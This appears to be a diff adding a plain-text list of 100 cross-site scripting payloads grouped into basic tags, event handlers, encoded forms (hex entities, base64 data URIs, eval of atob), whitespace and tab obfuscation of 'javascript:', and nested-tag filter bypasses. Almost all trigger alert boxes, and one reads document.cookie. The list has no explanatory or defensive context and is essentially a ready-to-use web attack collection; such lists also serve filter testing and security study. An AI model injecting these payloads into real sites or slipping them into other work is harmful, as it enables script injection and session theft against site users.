@@ -1,0 +1,114 @@
+1-20: Basic JavaScript Payloads
+
+<script>alert(1)</script>
+<img src="x" onerror="alert(1)">
+<svg/onload=alert(1)>
+<iframe src="javascript:alert(1)"></iframe>
+<body onload=alert(1)>
+<a href="javascript:alert(1)">Click me</a>
+<svg><desc><![CDATA[</desc><script>alert(1)//]]></script></svg>
+<input onfocus="alert(1)">
+<img src=x onmouseover=alert(1)>
+<iframe srcdoc="<script>alert(1)</script>"></iframe>
+<embed src="data:text/html,<script>alert(1)</script>">
+<object data="data:text/html,<script>alert(1)</script>"></object>
+<meta http-equiv="refresh" content="0;url=javascript:alert(1)">
+<form><button formaction="javascript:alert(1)">Submit</button></form>
+<math><mtext><script>alert(1)</script></mtext></math>
+<xss><script>alert(1)</script></xss>
+<textarea onfocus="alert(1)">
+<a href="javascript:confirm(1)">Click</a>
+<details ontoggle="alert(1)">
+<marquee onstart="alert(1)">
+
+21-40: Event Handlers Payloads
+
+<img src=x onerror=alert(1)>
+<div onmouseover="alert(1)">Hover me</div>
+<input type="text" onfocus="alert(1)">
+<body onload="alert(1)">
+<a onmouseover="alert(1)">Hover me</a>
+<button onclick="alert(1)">Click me</button>
+<video src=x onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<form onsubmit="alert(1)">
+<select onchange="alert(1)">
+<keygen onfocus="alert(1)">
+<label onmouseover="alert(1)">Hover here</label>
+<a href="#" onmousedown="alert(1)">Click me</a>
+<div onmouseout="alert(1)">
+<p onmouseup="alert(1)">
+<textarea onkeydown="alert(1)">
+<textarea onkeyup="alert(1)">
+<input type="text" onblur="alert(1)">
+<input type="text" onfocus="alert(1)">
+<iframe onload="alert(1)">
+
+41-60: Encoded Payloads (Hex, ASCII, Base64)
+
+<img src=&#x6A;avascript:alert(1)>
+<a href="&#x6A;avascript:alert(1)">Click me</a>
+<iframe src="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="></iframe>
+<object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="></object>
+<embed src="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">
+<body onload="eval(atob('YWxlcnQoMSk='))">
+<img src="&#106;avascript:alert(1)">
+<a href="&#x6A;avascript:alert('XSS')">Click me</a>
+<iframe srcdoc="<script>alert(1)</script>"></iframe>
+<meta http-equiv="refresh" content="0;url=javascript:alert(1)">
+<svg/onload="eval(atob('YWxlcnQoMSk='))">
+<body onload="eval(atob('YWxlcnQoMSk='))">
+<img src="data:image/svg+xml;base64,PHN2ZyBvbmxvYWQ9YWxlcnQoMSk+">
+<video src="data:video/mp4;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="></video>
+<audio src="data:audio/mp3;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="></audio>
+<math><mtext>&#x6A;avascript:alert(1)</mtext></math>
+<img src="&#x6A;avascript:alert('XSS')">
+<div onmouseover="eval(atob('YWxlcnQoMSk='))">Hover here</div>
+<iframe src="data:text/html;base64,PHNjcmlwdD5jb25maXJtKDEpPC9zY3JpcHQ+"></iframe>
+<img src="data:image/png;base64,PHN2ZyBvbmxvYWQ9YWxlcnQoMSk+">
+
+61-80: Whitespace and Tab Injection Payloads
+
+<img src="java&#x09;script:alert(1)">
+<a href="java&#x09;script:alert(1)">Click me</a>
+<img src="java&#x0A;script:alert(1)">
+<a href="java&#x0A;script:alert(1)">Click me</a>
+<img src="java&#x0D;script:alert(1)">
+<a href="java&#x0D;script:alert(1)">Click me</a>
+<a href="java&#x0D;&#x0A;script:alert(1)">Click me</a>
+<img src="java&#x09;&#x0D;script:alert(1)">
+<a href="java&#x09;&#x0D;script:alert(1)">Click me</a>
+<a href="java&#32;script:alert(1)">Click me</a>
+<img src="java&#32;script:alert(1)">
+<img src="jav&#x09;&#x0D;ascript:alert(1)">
+<a href="jav&#x09;&#x0D;ascript:alert(1)">Click me</a>
+<img src="jav&#x0A;&#x0D;ascript:alert(1)">
+<a href="jav&#x0A;&#x0D;ascript:alert(1)">Click me</a>
+<img src="jav&#x0A;ascript:alert(1)">
+<a href="jav&#x0A;ascript:alert(1)">Click me</a>
+<img src="jav&#x0D;ascript:alert(1)">
+<a href="jav&#x0D;ascript:alert(1)">Click me</a>
+<img src="jav&#x09;&#x0D;ascript:alert(1)">
+
+81-100: Tag Manipulation Payloads
+
+<scr<script>ipt>alert(1)</scr<script>ipt>
+<scr<script>ipt>alert(document.cookie)</scr<script>ipt>
+<svg><desc><![CDATA[</desc><script>alert(1)//]]></script></svg>
+<xmp><iframe src="javascript:alert(1)"></iframe></xmp>
+<math><annotation-xml encoding="text/html"><svg><script>alert(1)</script></svg></annotation-xml></math>
+<xss><script>alert(1)</script></xss>
+<iframe srcdoc="<scr<script>ipt>alert(1)</scr<script>ipt>"></iframe>
+<iframe src="data:text/html,<scr<script>ipt>alert(1)</scr<script>ipt>"></iframe>
+<meta http-equiv="refresh" content="0;url=javascript:alert(1)">
+<object data="data:text/html,<scr<script>ipt>alert(1)</scr<script>ipt>"></object>
+<iframe src="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="></iframe>
+<embed src="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">
+<math><mtext><scr<script>ipt>alert(1)</scr<script>ipt></mtext></math>
+<xss><scr<script>ipt>alert(1)</scr<script>ipt></xss>
+<svg><script>alert(1)</script></svg>
+<iframe src="javascript:alert(1)"></iframe>
+<img src="x" onerror="alert(1)">
+<a href="javascript:alert(1)">Click me</a>
+<iframe onload="alert(1)">
+<svg/onload=alert(1)>
